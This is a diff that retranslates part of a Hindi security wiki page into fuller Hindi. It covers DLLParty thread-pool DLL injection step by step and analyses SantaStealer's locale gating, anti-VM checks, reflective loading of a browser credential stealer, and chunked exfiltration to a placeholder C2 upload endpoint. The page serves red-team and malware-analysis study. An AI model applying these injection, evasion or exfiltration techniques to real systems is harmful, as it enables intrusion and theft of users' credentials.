-DLLParty, PoolParty-style thread-pool injection को इस तरह अपनाता है कि मौजूदा target worker injected callback stub को execute करने के बजाय `LoadLibraryA` call करे। इसका dispatch primitive, target pool के I/O completion port पर queued `TP_DIRECT` completion है। इससे process permissions bypass नहीं होते: PoC `OpenProcess(PROCESS_ALL_ACCESS)` call करता है और उसे readable/writable target memory तथा duplicable worker-factory और completion-port handles की ज़रूरत होती है।<sup>[[46]](#references)[[47]](#references)</sup>
+DLLParty, PoolParty-शैली के थ्रेड-पूल इंजेक्शन को इस तरह अनुकूलित करता है कि मौजूदा टार्गेट वर्कर, इंजेक्ट किए गए कॉलबैक स्टब को चलाने के बजाय `LoadLibraryA` को कॉल करे। इसका डिस्पैच प्रिमिटिव, टार्गेट पूल के I/O कंप्लीशन पोर्ट पर क्यू किया गया `TP_DIRECT` कंप्लीशन है। यह प्रोसेस अनुमतियों को बायपास नहीं करता: PoC `OpenProcess(PROCESS_ALL_ACCESS)` को कॉल करता है और इसके लिए पढ़ने/लिखने योग्य टार्गेट मेमोरी तथा डुप्लिकेट किए जा सकने वाले वर्कर-फ़ैक्टरी और कंप्लीशन-पोर्ट हैंडल आवश्यक हैं।<sup>[[46]](#references)[[47]](#references)</sup>
 
-Windows x64 पर, worker `RCX` में अपने stack-backed `TP_CALLBACK_INSTANCE` का pointer पास करता है, जो पहला callback argument है। `LoadLibraryA` इसी pointer को `LPCSTR` मानता है। परीक्षण किए गए path में, `TppWorkerThread` pointer को `RSP+0x178` पर बनाता है, जबकि उस object में उसका पहला सामान्य write `RSP+0x1d0` पर होता है। इसलिए, इस 0x58-byte prefix में फिट होने वाला null-terminated DLL path dispatch से पहले overwrite हुए बिना instance की शुरुआत में रखा जा सकता है। यह किसी विशिष्ट build पर किया गया अवलोकन है, Windows ABI की documented guarantee नहीं।<sup>[[46]](#references)[[47]](#references)</sup>
+Windows x64 पर, वर्कर अपने स्टैक-आधारित `TP_CALLBACK_INSTANCE` का पॉइंटर `RCX` में देता है, जो पहला कॉलबैक आर्ग्युमेंट है। `LoadLibraryA` उसी पॉइंटर को `LPCSTR` के रूप में समझता है। परीक्षित पथ में, `TppWorkerThread` पॉइंटर को `RSP+0x178` पर बनाता है, जबकि उस ऑब्जेक्ट में उसका पहला सामान्य लेखन `RSP+0x1d0` पर होता है। इसलिए, इस 0x58-बाइट उपसर्ग में समा सकने वाला नल-टर्मिनेटेड DLL पथ इंस्टेंस की शुरुआत में रखा जा सकता है और डिस्पैच से पहले उस पर ओवरराइट नहीं होगा। यह किसी विशिष्ट बिल्ड का अवलोकन है, Windows ABI की दस्तावेज़ित गारंटी नहीं।<sup>[[46]](#references)[[47]](#references)</sup>
 
-संदर्भ workflow यह है:<sup>[[46]](#references)[[47]](#references)</sup>
+संदर्भ वर्कफ़्लो यह है:<sup>[[46]](#references)[[47]](#references)</sup>
 
-1. `NtQuerySystemInformation(SystemHandleInformation)` से target के handles enumerate करें और object types query करके `TpWorkerFactory` पहचानें। Worker-factory handle duplicate करें और `WorkerFactoryBasicInformation` query करें; `StartParameter` से remote `TP_POOL` मिलता है। `TotalWorkerCount == 0` वाली factories को छोड़ दें।
-2. `TP_POOL.CompletionPort` पढ़ें और pool की private worker list को traverse करें। परीक्षण किए गए Windows 10 19045 x64 build (`ntdll.dll 10.0.19041.4842`) में, इसका head `pool+0x60` पर है; हर link `worker+0x10` पर है, इसलिए `worker+0x38` पर callback-instance slot, `link+0x28` के बराबर है। PoC pointer alignment, link reciprocity, pool ownership, nonzero thread IDs, repeated nodes और stable list head की जाँच करता है।
-3. DLL path को हर recovered worker slot में लिखें, क्योंकि queued completion को कोई भी worker consume कर सकता है। Writable target memory में `Callback = LoadLibraryA` वाला `TP_DIRECT` रखें। PoC `VirtualAllocEx` के बजाय worker stack पर `last_slot-0x500` का उपयोग करता है; यह offset experimental है और active stack data से टकराना नहीं चाहिए।
-4. Target completion-port handle duplicate करें और `ZwSetIoCompletion(port, remote_direct, 0, 0, 0)` call करें। Remote `TP_DIRECT` address completion key है। इसके बाद कोई मौजूदा worker, overwrite किए गए callback-instance pointer के साथ `LoadLibraryA` invoke करता है और target के लिए पहले से accessible DLL load करता है।
+1. `NtQuerySystemInformation(SystemHandleInformation)` से टार्गेट के हैंडल सूचीबद्ध करें और ऑब्जेक्ट प्रकारों की क्वेरी करके `TpWorkerFactory` की पहचान करें। वर्कर-फ़ैक्टरी हैंडल डुप्लिकेट करें और `WorkerFactoryBasicInformation` की क्वेरी करें; `StartParameter` से रिमोट `TP_POOL` मिलता है। `TotalWorkerCount == 0` वाली फ़ैक्टरियों को छोड़ दें।
+2. `TP_POOL.CompletionPort` पढ़ें और पूल की निजी वर्कर सूची में आगे बढ़ें। परीक्षित Windows 10 19045 x64 बिल्ड (`ntdll.dll 10.0.19041.4842`) में, इसका हेड `pool+0x60` पर है; हर लिंक `worker+0x10` पर है, इसलिए कॉलबैक-इंस्टेंस स्लॉट `worker+0x38` पर `link+0x28` के बराबर है। PoC पॉइंटर अलाइनमेंट, लिंक की पारस्परिकता, पूल का स्वामित्व, गैर-शून्य थ्रेड ID, दोहराए गए नोड और स्थिर सूची हेड की जाँच करता है।
+3. DLL पथ को पुनर्प्राप्त किए गए **हर** वर्कर स्लॉट में लिखें, क्योंकि कतारबद्ध completion को कोई भी वर्कर संसाधित कर सकता है। लिखने योग्य लक्ष्य मेमोरी में `TP_DIRECT` रखें, जिसमें `Callback = LoadLibraryA` हो। PoC, `VirtualAllocEx` के बजाय वर्कर स्टैक पर `last_slot-0x500` का उपयोग करता है; यह ऑफ़सेट प्रयोगात्मक है और सक्रिय स्टैक डेटा से टकराना नहीं चाहिए।
+4. लक्ष्य completion-port हैंडल की प्रतिलिपि बनाएँ और `ZwSetIoCompletion(port, remote_direct, 0, 0, 0)` कॉल करें। रिमोट `TP_DIRECT` पता completion key है। फिर कोई मौजूदा वर्कर अपने ओवरराइट किए गए callback-instance पॉइंटर के साथ `LoadLibraryA` चलाता है और लक्ष्य के लिए पहले से सुलभ DLL लोड करता है।
 
-PoC target PID (`DLLParty.exe <target_pid>`) लेता है और `DLLParty.cpp` में hard-coded DLL path का उपयोग करता है; x64 executable बनाने से पहले ऐसा path सेट करें जो target के लिए accessible हो। यह अपने process के `LoadLibraryA` address को remote callback के रूप में भी इस्तेमाल करता है, इसलिए मानता है कि वह address target में valid है। Code, path की length को 0x58-byte prefix से नहीं जाँचता और न ही यह सुनिश्चित करता है कि worker traversal को indexing से पहले कोई slot मिला है। Target build के लिए private offsets, stack layout और writable space को फिर से verify करें। `CreateRemoteThreadEx`, shellcode और `VirtualAllocEx` का उपयोग न करने से cross-process writes या DLL-load telemetry समाप्त नहीं होते।<sup>[[46]](#references)[[47]](#references)</sup>
+PoC लक्ष्य PID (`DLLParty.exe <target_pid>`) लेता है और `DLLParty.cpp` में हार्ड-कोड किया हुआ DLL पथ उपयोग करता है; x64 एक्ज़ीक्यूटेबल बनाने से पहले ऐसा पथ सेट करें जो लक्ष्य के लिए सुलभ हो। यह रिमोट कॉलबैक के रूप में अपनी प्रक्रिया के `LoadLibraryA` पते का भी उपयोग करता है, इसलिए यह मानता है कि वह पता लक्ष्य में मान्य है। कोड पथ की लंबाई को 0x58-बाइट प्रीफ़िक्स से तुलना करके नहीं जाँचता, न ही यह सुनिश्चित करता है कि अंतिम एलिमेंट को इंडेक्स करने से पहले वर्कर ट्रैवर्सल को कोई स्लॉट मिला था। लक्ष्य बिल्ड के लिए निजी ऑफ़सेट, स्टैक लेआउट और लिखने योग्य स्थान को दोबारा सत्यापित करें। `CreateRemoteThreadEx`, शेलकोड और `VirtualAllocEx` को छोड़ देने से प्रक्रियाओं के बीच मेमोरी लिखना या DLL लोड होने की टेलीमेट्री समाप्त नहीं होती।<sup>[[46]](#references)[[47]](#references)</sup>
 
-## Fileless evasion और credential theft के लिए SantaStealer tradecraft
+## <span class="translation-source-anchor" id="santastealer-tradecraft-for-fileless-evasion-and-credential-theft"></span>फ़ाइलरहित बचाव और क्रेडेंशियल चोरी के लिए SantaStealer की कार्य-पद्धति
 
-SantaStealer (उर्फ BluelineStealer) दिखाता है कि आधुनिक info-stealers एक ही workflow में AV bypass, anti-analysis और credential access को कैसे जोड़ते हैं।<sup>[[24]](#references)</sup>
+SantaStealer (जिसे BluelineStealer के नाम से भी जाना जाता है) दिखाता है कि आधुनिक इन्फ़ो-स्टीलर AV बायपास, विश्लेषण-विरोधी उपाय और क्रेडेंशियल तक पहुँच को एक ही कार्यप्रवाह में कैसे मिलाते हैं।<sup>[[24]](#references)</sup>
 
-### Keyboard layout gating और sandbox delay
+### <span class="translation-source-anchor" id="keyboard-layout-gating--sandbox-delay"></span>कीबोर्ड लेआउट गेटिंग और सैंडबॉक्स विलंब
 
-- एक config flag (`anti_cis`), `GetKeyboardLayoutList` के ज़रिए installed keyboard layouts को enumerate करता है। अगर Cyrillic layout मिलता है, तो sample एक खाली `CIS` marker छोड़ता है और stealers चलाने से पहले terminate हो जाता है। इससे वह excluded locales पर detonate नहीं होता, जबकि hunting artifact मौजूद रहता है।
+- एक कॉन्फ़िगरेशन फ़्लैग (`anti_cis`), `GetKeyboardLayoutList` के ज़रिए इंस्टॉल किए गए कीबोर्ड लेआउट की सूची बनाता है। यदि कोई सिरिलिक लेआउट मिलता है, तो सैंपल एक खाली `CIS` मार्कर बनाकर स्टीलर चलाने से पहले समाप्त हो जाता है। इससे यह सुनिश्चित होता है कि वह बाहर रखे गए लोकेल में कभी सक्रिय न हो, जबकि जाँच के लिए एक आर्टिफ़ैक्ट छोड़ जाता है।
 
 ```c
 HKL layouts[64];
@@ -1546,80 +1546,81 @@ for (int i = 0; i < count; i++) {
 Sleep(exec_delay_seconds * 1000); // config-controlled delay to outlive sandboxes
 ```
 
-### Layered `check_antivm` logic
+### <span class="translation-source-anchor" id="layered-check_antivm-logic"></span>स्तरित `check_antivm` लॉजिक
 
-- Variant A process list को scan करता है, हर नाम का custom rolling checksum निकालता है और उसे debuggers/sandboxes की embedded blocklists से मिलाता है; फिर computer name पर checksum दोहराता है और `C:\analysis` जैसी working directories की जाँच करता है।
-- Variant B system properties की जाँच करता है (process-count floor, हाल का uptime), VirtualBox additions का पता लगाने के लिए `OpenServiceA("VBoxGuest")` कॉल करता है और single-stepping का पता लगाने के लिए sleeps के आसपास timing checks करता है। कोई भी संकेत मिलने पर modules लॉन्च होने से पहले प्रक्रिया रोक दी जाती है।
+- वैरिएंट A प्रक्रिया सूची में आगे बढ़ता है, कस्टम रोलिंग चेकसम से हर नाम का हैश बनाता है और उसे डीबगर/सैंडबॉक्स की एम्बेडेड ब्लॉकलिस्ट से मिलाता है; यह कंप्यूटर नाम पर भी चेकसम दोहराता है और `C:\analysis` जैसी कार्यशील डायरेक्टरी जाँचता है।
+- वैरिएंट B सिस्टम गुणों (प्रक्रियाओं की न्यूनतम संख्या, हाल का अपटाइम) का निरीक्षण करता है, VirtualBox ऐडिशन का पता लगाने के लिए `OpenServiceA("VBoxGuest")` कॉल करता है और सिंगल-स्टेपिंग का पता लगाने हेतु स्लीप के आसपास समय-जाँच करता है। कोई भी संकेत मिलने पर मॉड्यूल लॉन्च होने से पहले प्रक्रिया रोक दी जाती है।
 
-### Fileless helper + double ChaCha20 reflective loading
+### <span class="translation-source-anchor" id="fileless-helper--double-chacha20-reflective-loading"></span>फ़ाइलरहित हेल्पर और डबल ChaCha20 रिफ़्लेक्टिव लोडिंग
 
-- Primary DLL/EXE में Chromium credential helper embedded होता है, जिसे या तो disk पर drop किया जाता है या memory में manually map किया जाता है; fileless mode में यह स्वयं imports/relocations resolve करता है, इसलिए helper के कोई artifacts नहीं लिखे जाते।
-- यह helper दूसरे चरण के DLL को ChaCha20 से दो बार encrypted करके रखता है (दो 32-byte keys + 12-byte nonces)। दोनों passes के बाद, यह blob को reflectively load करता है (`LoadLibrary` के बिना) और [ChromElevator](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption) से लिए गए exports `ChromeElevator_Initialize/ProcessAllBrowsers/Cleanup` को कॉल करता है।<sup>[[25]](#references)</sup>
-- ChromElevator routines direct-syscall reflective process hollowing का उपयोग करके live Chromium browser में inject करते हैं, AppBound Encryption keys विरासत में लेते हैं और ABE hardening के बावजूद SQLite databases से सीधे passwords/cookies/credit cards decrypt करते हैं।
+- मुख्य DLL/EXE में Chromium क्रेडेंशियल हेल्पर एम्बेड होता है, जिसे या तो डिस्क पर लिखा जाता है या मेमोरी में मैन्युअल रूप से मैप किया जाता है; फ़ाइलरहित मोड में यह हेल्पर बिना कोई आर्टिफ़ैक्ट लिखे इम्पोर्ट/रिलोकेशन स्वयं हल करता है।
+- यह हेल्पर दूसरे चरण की DLL को ChaCha20 से दो बार एन्क्रिप्ट करके संग्रहीत करता है (दो 32-बाइट कुंजियाँ और 12-बाइट नॉनस)। दोनों चरणों के बाद, यह ब्लॉब को रिफ़्लेक्टिव तरीके से लोड करता है (`LoadLibrary` के बिना) और [ChromElevator](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption) से निकाले गए `ChromeElevator_Initialize/ProcessAllBrowsers/Cleanup` एक्सपोर्ट कॉल करता है।<sup>[[25]](#references)</sup>
+- ChromElevator रूटीन, लाइव Chromium ब्राउज़र में इंजेक्ट करने, AppBound Encryption कुंजियाँ विरासत में लेने और ABE हार्डनिंग के बावजूद SQLite डेटाबेस से सीधे पासवर्ड/कुकीज़/क्रेडिट कार्ड डिक्रिप्ट करने के लिए डायरेक्ट-सिसकॉल रिफ़्लेक्टिव प्रोसेस होलोइंग का उपयोग करते हैं।
 
-### Modular in-memory collection & chunked HTTP exfil
 
-- `create_memory_based_log` global `memory_generators` function-pointer table पर iterate करता है और हर enabled module (Telegram, Discord, Steam, screenshots, documents, browser extensions आदि) के लिए एक thread शुरू करता है। हर thread साझा buffers में results लिखता है और लगभग 45s की join window के बाद अपनी file count की रिपोर्ट करता है।
-- काम पूरा होने पर, statically linked `miniz` library से सब कुछ `%TEMP%\\Log.zip` के रूप में zip किया जाता है। फिर `ThreadPayload1` 15s तक sleep करता है और archive को HTTP POST के ज़रिए 10 MB chunks में `http://<C2>:6767/upload` पर भेजता है; इस दौरान browser `multipart/form-data` boundary (`----WebKitFormBoundary***`) को spoof किया जाता है। हर chunk में `User-Agent: upload`, `auth: <build_id>`, वैकल्पिक `w: <campaign_tag>` जोड़ा जाता है, और आखिरी chunk में `complete: true` जोड़ा जाता है ताकि C2 को पता चले कि reassembly पूरी हो गई है।
+### <span class="translation-source-anchor" id="modular-in-memory-collection--chunked-http-exfil"></span>मॉड्यूलर इन-मेमोरी संग्रह और खंडों में HTTP डेटा-निकासी
+
+- `create_memory_based_log` वैश्विक `memory_generators` फ़ंक्शन-पॉइंटर तालिका पर पुनरावृत्ति करता है और प्रत्येक सक्षम मॉड्यूल (Telegram, Discord, Steam, स्क्रीनशॉट, दस्तावेज़, ब्राउज़र एक्सटेंशन आदि) के लिए एक थ्रेड शुरू करता है। प्रत्येक थ्रेड साझा बफ़र में परिणाम लिखता है और लगभग 45 सेकंड की जॉइन अवधि के बाद अपनी फ़ाइलों की संख्या बताता है।
+- काम पूरा होने पर, सब कुछ स्थिर रूप से लिंक की गई `miniz` लाइब्रेरी से `%TEMP%\\Log.zip` के रूप में ज़िप किया जाता है। इसके बाद `ThreadPayload1` 15 सेकंड रुकता है और HTTP POST के ज़रिए संग्रह को 10 MB के खंडों में `http://<C2>:6767/upload` पर भेजता है, ब्राउज़र के `multipart/form-data` बाउंड्री (`----WebKitFormBoundary***`) की नकल करते हुए। हर खंड में `User-Agent: upload`, `auth: <build_id>`, वैकल्पिक `w: <campaign_tag>` जोड़ा जाता है, और अंतिम खंड में `complete: true` जोड़ा जाता है, ताकि C2 को पता चल सके कि पुनः संयोजन पूरा हो गया है।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [उन्नत Evasion Tradecraft: Precision Module Stomping](https://medium.com/@toneillcodes/advanced-evasion-tradecraft-precision-module-stomping-b51feb0978fe)
+- [1] [उन्नत बचाव-युक्तियाँ: सटीक मॉड्यूल स्टॉम्पिंग](https://medium.com/@toneillcodes/advanced-evasion-tradecraft-precision-module-stomping-b51feb0978fe)
 - [2] [toneillcodes/windows-process-injection](https://github.com/toneillcodes/windows-process-injection)
-- [3] [Crystal Kit – ब्लॉग](https://rastamouse.me/crystal-kit/)
-- [4] [Crystal-Kit – GitHub](https://github.com/rasta-mouse/Crystal-Kit)
-- [5] [Elastic – Call stacks: malware को अब मुफ्त छूट नहीं](https://www.elastic.co/security-labs/call-stacks-no-more-free-passes-for-malware)
-- [6] [Crystal Palace – दस्तावेज़](https://tradecraftgarden.org/docs.html)
+- [3] [क्रिस्टल किट – ब्लॉग](https://rastamouse.me/crystal-kit/)
+- [4] [क्रिस्टल-किट – GitHub](https://github.com/rasta-mouse/Crystal-Kit)
+- [5] [Elastic – कॉल स्टैक: मैलवेयर को अब मुफ़्त में कोई छूट नहीं](https://www.elastic.co/security-labs/call-stacks-no-more-free-passes-for-malware)
+- [6] [क्रिस्टल पैलेस – दस्तावेज़](https://tradecraftgarden.org/docs.html)
 - [7] [simplehook – नमूना](https://tradecraftgarden.org/simplehook.html)
 - [8] [stackcutting – नमूना](https://tradecraftgarden.org/stackcutting.html)
-- [9] [Draugr – call-stack spoofing PIC](https://github.com/NtDallas/Draugr)
-- [10] [Unit42 – DarkCloud Stealer के लिए नया Infection Chain और ConfuserEx-आधारित Obfuscation](https://unit42.paloaltonetworks.com/new-darkcloud-stealer-infection-chain/)
-- [11] [Synacktiv – क्या आपको अपने zero trust पर भरोसा करना चाहिए? Zscaler posture checks को bypass करना](https://www.synacktiv.com/en/publications/should-you-trust-your-zero-trust-bypassing-zscaler-posture-checks.html)
-- [12] [Check Point Research – ToolShell से पहले: Storm-2603 के पिछले Ransomware Operations की पड़ताल](https://research.checkpoint.com/2025/before-toolshell-exploring-storm-2603s-previous-ransomware-operations/)
-- [13] [Hexacorn – DLL ForwardSideLoading: Forwarded Exports का दुरुपयोग](https://www.hexacorn.com/blog/2025/08/19/dll-forwardsideloading/)
-- [14] [Windows 11 Forwarded Exports की सूची (apis_fwd.txt)](https://hexacorn.com/d/apis_fwd.txt)
-- [15] [Microsoft Learn – Dynamic-link library की search order](https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order)
-- [16] [Microsoft Learn – Process security और access rights](https://learn.microsoft.com/en-us/windows/win32/procthread/process-security-and-access-rights)
+- [9] [Draugr – कॉल-स्टैक स्पूफ़िंग PIC](https://github.com/NtDallas/Draugr)
+- [10] [Unit42 – DarkCloud Stealer के लिए नई संक्रमण शृंखला और ConfuserEx-आधारित अस्पष्टीकरण](https://unit42.paloaltonetworks.com/new-darkcloud-stealer-infection-chain/)
+- [11] [Synacktiv – क्या आपको अपने ज़ीरो ट्रस्ट पर भरोसा करना चाहिए? Zscaler के पोश्चर चेक को बायपास करना](https://www.synacktiv.com/en/publications/should-you-trust-your-zero-trust-bypassing-zscaler-posture-checks.html)
+- [12] [Check Point Research – ToolShell से पहले: Storm-2603 के पिछले रैंसमवेयर अभियानों की पड़ताल](https://research.checkpoint.com/2025/before-toolshell-exploring-storm-2603s-previous-ransomware-operations/)
+- [13] [Hexacorn – DLL ForwardSideLoading: फ़ॉरवर्ड किए गए एक्सपोर्ट का दुरुपयोग](https://www.hexacorn.com/blog/2025/08/19/dll-forwardsideloading/)
+- [14] [Windows 11 फ़ॉरवर्ड किए गए एक्सपोर्ट की सूची (apis_fwd.txt)](https://hexacorn.com/d/apis_fwd.txt)
+- [15] [Microsoft Learn – डायनेमिक-लिंक लाइब्रेरी खोज क्रम](https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order)
+- [16] [Microsoft Learn – प्रोसेस सुरक्षा और एक्सेस अधिकार](https://learn.microsoft.com/en-us/windows/win32/procthread/process-security-and-access-rights)
 - [17] [Microsoft – EKU संदर्भ (MS-PPSEC)](https://learn.microsoft.com/openspecs/windows_protocols/ms-ppsec/651a90f3-e1f5-4087-8503-40d804429a88)
-- [18] [Sysinternals – Process Monitor](https://learn.microsoft.com/sysinternals/downloads/procmon)
-- [19] [CreateProcessAsPPL launcher](https://github.com/2x7EQ13/CreateProcessAsPPL)
-- [20] [Zero Salarium – Protected Process Light (PPL) के सहारे EDRs का मुकाबला](https://www.zerosalarium.com/2025/08/countering-edrs-with-backing-of-ppl-protection.html)
-- [21] [Zero Salarium – Folder Redirect Technique से Windows Defender के Protective Shell को तोड़ना](https://www.zerosalarium.com/2025/09/Break-Protective-Shell-Windows-Defender-Folder-Redirect-Technique-Symlink.html)
-- [22] [Microsoft – mklink command संदर्भ](https://learn.microsoft.com/windows-server/administration/windows-commands/mklink)
-- [23] [Check Point Research – Pure Curtain के पीछे: RAT से Builder और फिर Coder तक](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [24] [Rapid7 – SantaStealer आ रहा है: एक नया, महत्वाकांक्षी Infostealer](https://www.rapid7.com/blog/post/tr-santastealer-is-coming-to-town-a-new-ambitious-infostealer-advertised-on-underground-forums)
-- [25] [ChromElevator – Chrome App Bound Encryption Decryption](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption)
-- [26] [Check Point Research – GachiLoader: API Tracing से Node.js Malware को निष्प्रभावी करना](https://research.checkpoint.com/2025/gachiloader-node-js-malware-with-api-tracing/)
-- [27] [Sleeping Beauty: Crystal Palace के साथ Adaptix को सुलाना](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty/)
-- [28] [SensePost – Process Parameter Poisoning](https://sensepost.com/blog/2026/process-parameter-poisoning/)
-- [29] [Orange Cyberdefense – p3-loader](https://github.com/Orange-Cyberdefense/p3-loader)
-- [30] [Sleeping Beauty II: CFG, CET, और Stack Spoofing](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty-ii)
-- [31] [Ekko sleep obfuscation](https://github.com/Cracked5pider/Ekko)
+- [18] [सिसइंटरनल्स – प्रोसेस मॉनिटर](https://learn.microsoft.com/sysinternals/downloads/procmon)
+- [19] [CreateProcessAsPPL लॉन्चर](https://github.com/2x7EQ13/CreateProcessAsPPL)
+- [20] [Zero Salarium – संरक्षित प्रोसेस लाइट (PPL) के समर्थन से EDR का मुकाबला](https://www.zerosalarium.com/2025/08/countering-edrs-with-backing-of-ppl-protection.html)
+- [21] [Zero Salarium – फ़ोल्डर रीडायरेक्ट तकनीक से Windows Defender के सुरक्षा कवच को तोड़ना](https://www.zerosalarium.com/2025/09/Break-Protective-Shell-Windows-Defender-Folder-Redirect-Technique-Symlink.html)
+- [22] [Microsoft – mklink कमांड संदर्भ](https://learn.microsoft.com/windows-server/administration/windows-commands/mklink)
+- [23] [Check Point Research – शुद्ध पर्दे के पीछे: RAT से बिल्डर और फिर कोडर तक](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [24] [Rapid7 – SantaStealer शहर में आ रहा है: एक नया, महत्वाकांक्षी जानकारी चुराने वाला मैलवेयर](https://www.rapid7.com/blog/post/tr-santastealer-is-coming-to-town-a-new-ambitious-infostealer-advertised-on-underground-forums)
+- [25] [ChromElevator – Chrome App Bound एन्क्रिप्शन डिक्रिप्शन](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption)
+- [26] [Check Point Research – GachiLoader: API ट्रेसिंग से Node.js मैलवेयर को निष्प्रभावी करना](https://research.checkpoint.com/2025/gachiloader-node-js-malware-with-api-tracing/)
+- [27] [स्लीपिंग ब्यूटी: Crystal Palace के साथ Adaptix को सुलाना](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty/)
+- [28] [SensePost – प्रोसेस पैरामीटर पॉइज़निंग](https://sensepost.com/blog/2026/process-parameter-poisoning/)
+- [29] [ऑरेंज साइबरडिफेंस – p3-loader](https://github.com/Orange-Cyberdefense/p3-loader)
+- [30] [स्लीपिंग ब्यूटी II: CFG, CET और स्टैक स्पूफिंग](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty-ii)
+- [31] [Ekko स्लीप ऑब्फ़स्केशन](https://github.com/Cracked5pider/Ekko)
 - [32] [SysWhispers4 – GitHub](https://github.com/JoasASantos/SysWhispers4)
-- [33] [blog.xpnsec.com - अपने Dotnet Etw को छिपाना](https://blog.xpnsec.com/hiding-your-dotnet-etw)
+- [33] [blog.xpnsec.com - अपना Dotnet Etw छिपाना](https://blog.xpnsec.com/hiding-your-dotnet-etw)
 - [34] [repnz/etw-providers-docs](https://github.com/repnz/etw-providers-docs)
-- [35] [trustedsec.com - Red Team Operations में Chrome Remote Desktop का दुरुपयोग: एक व्यावहारिक मार्गदर्शिका](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide)
-- [36] [Check Point Research - BTR Reforged: Defender के Remediation Driver को Kernel Operation Primitive के रूप में हथियार बनाना](https://research.checkpoint.com/2026/btr-reforged-weaponizing-defenders-remediation-driver-as-a-kernel-operation-primitive/)
+- [35] [trustedsec.com - रेड टीम अभियानों में Chrome Remote Desktop का दुरुपयोग: एक व्यावहारिक मार्गदर्शिका](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide)
+- [36] [Check Point Research - BTR Reforged: Defender के Remediation Driver को कर्नेल ऑपरेशन प्रिमिटिव के रूप में हथियार बनाना](https://research.checkpoint.com/2026/btr-reforged-weaponizing-defenders-remediation-driver-as-a-kernel-operation-primitive/)
 - [37] [Dump-GUY - BTR_CLI](https://github.com/Dump-GUY/BTR_CLI)
-- [38] [MDSec Function Peekaboo का companion code](https://github.com/mdsecactivebreach/functionpeekaboo)
-- [39] [MDSec - Function Peekaboo: LLVM का उपयोग करके Self-Masking Functions बनाना](https://mdsec.co.uk/2025/10/function-peekaboo-crafting-self-masking-functions-using-llvm/)
+- [38] [MDSec Function Peekaboo का सहयोगी कोड](https://github.com/mdsecactivebreach/functionpeekaboo)
+- [39] [MDSec - Function Peekaboo: LLVM का उपयोग करके स्वयं को छिपाने वाले फ़ंक्शन बनाना](https://mdsec.co.uk/2025/10/function-peekaboo-crafting-self-masking-functions-using-llvm/)
 - [40] [Microsoft Learn - VirtualProtect](https://learn.microsoft.com/en-us/windows/win32/api/memoryapi/nf-memoryapi-virtualprotect)
-- [41] [TwoSevenOneT - InjectSetConsole source](https://github.com/TwoSevenOneT/InjectSetConsole)
-- [42] [Microsoft Learn - CreatePipe function](https://learn.microsoft.com/en-us/windows/win32/api/namedpipeapi/nf-namedpipeapi-createpipe)
-- [43] [Microsoft Learn - Redirected Input और Output के साथ Child Process बनाना](https://learn.microsoft.com/en-us/windows/win32/procthread/creating-a-child-process-with-redirected-input-and-output)
-- [44] [Praetorian - GhostPack Necromancy: WasmForge के साथ C# Tools को फिर से गढ़ना](https://praetorian.com/blog/wasmforge-csharp-ghostpack-edr-evasion)
-- [45] [WasmForge - C# / .NET Projects को compile करना](https://github.com/praetorian-inc/wasmforge/blob/main/docs/CSHARP.md)
-- [46] [DLLParty proof-of-concept और source](https://github.com/epersic/DLLParty)
-- [47] [DLLParty — shellcodeless DLL injection के लिए thread pool internals का दुरुपयोग](https://medium.com/@persic.eno/dllparty-abusing-thread-pool-internals-for-shellcodeless-dll-injection-7c84106f7745)
-- [48] [EMBER2024 benchmark dataset और thrember tooling](https://github.com/FutureComputing4AI/EMBER2024)
-- [49] [Red team implants का मूल्यांकन करने के लिए EMBER2024 का उपयोग](https://mez0.cc/posts/evaluating-implants-with-ember/)
-- [50] [MSec Operations – Machine Learning-आधारित Detections से बचना](https://msecops.de/blog/posts/ml-evasion/)
-- [51] [Kaspersky Securelist – NetamLoader XAML-आधारित .NET loading framework](https://securelist.com/netamloader/121676)
-- [52] [Microsoft Learn – AMSI_RESULT enumeration](https://learn.microsoft.com/en-us/windows/win32/api/amsi/ne-amsi-amsi_result)
-- [53] [Microsoft Learn – IAntimalware::Scan method](https://learn.microsoft.com/en-us/windows/win32/api/amsi/nf-amsi-iantimalware-scan)
-- [54] [Zscaler ThreatLabz - 2CLoader का technical analysis](https://zscaler.com/blogs/security-research/2cloader-new-malware-loader-delivering-vidar-and-remus)
-- [55] [tprtdll-Injection का अवलोकन और export inventory](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/README.md)
-- [56] [Trusted-twin self-injection PoC](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_self.cpp)
-- [57] [Trusted-twin cross-process injection PoC](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_cross.cpp)
+- [41] [TwoSevenOneT - InjectSetConsole स्रोत](https://github.com/TwoSevenOneT/InjectSetConsole)
+- [42] [Microsoft Learn - CreatePipe फ़ंक्शन](https://learn.microsoft.com/en-us/windows/win32/api/namedpipeapi/nf-namedpipeapi-createpipe)
+- [43] [Microsoft Learn - रीडायरेक्ट किए गए इनपुट और आउटपुट के साथ चाइल्ड प्रोसेस बनाना](https://learn.microsoft.com/en-us/windows/win32/procthread/creating-a-child-process-with-redirected-input-and-output)
+- [44] [Praetorian - GhostPack Necromancy: WasmForge के साथ C# टूल्स को फिर से गढ़ना](https://praetorian.com/blog/wasmforge-csharp-ghostpack-edr-evasion)
+- [45] [WasmForge - C# / .NET प्रोजेक्ट्स को कंपाइल करना](https://github.com/praetorian-inc/wasmforge/blob/main/docs/CSHARP.md)
+- [46] [DLLParty का प्रूफ़-ऑफ़-कॉन्सेप्ट और स्रोत](https://github.com/epersic/DLLParty)
